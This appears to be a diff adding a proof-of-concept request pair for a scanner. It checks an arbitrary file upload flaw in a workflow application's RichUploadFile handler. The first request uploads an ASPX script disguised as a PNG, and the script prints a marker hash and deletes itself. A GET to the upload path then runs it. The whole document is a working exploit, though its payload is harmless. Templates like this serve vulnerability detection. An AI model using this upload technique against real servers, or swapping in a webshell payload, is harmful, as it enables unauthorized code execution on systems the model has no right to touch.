@@ -1,0 +1,20 @@
+POST /WF/Comm/Handler.ashx?DoType=HttpHandler&DoMethod=RichUploadFile&HttpHandlerName=BP.WF.HttpHandler.WF_Comm_Sys&Directory=Mazi HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Length: 367
+Content-Type: multipart/form-data; boundary=b2237e8d2568d8ea2d2d05cb81dfa346
+
+--b2237e8d2568d8ea2d2d05cb81dfa346
+Content-Disposition: form-data; name="edit"; filename="5e4abc9e0d.aspx"
+Content-Type: image/png
+
+<% 
+        Response.Write("56bc58c67eb59a4f50078753100e7f69")
+        CreateObject("Scripting.FileSystemObject").DeleteFile(server.mappath(Request.ServerVariables("SCRIPT_NAME")))
+        %>
+--b2237e8d2568d8ea2d2d05cb81dfa346--
+
+GET /DataUser/RichTextFile/Mazi/5e4abc9e0d.aspx HTTP/1.1
